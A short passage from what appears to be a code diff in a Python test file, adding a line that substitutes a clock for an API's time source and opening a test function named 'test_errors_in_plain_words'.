+    api.time = clock
 
 
 def test_errors_in_plain_words():
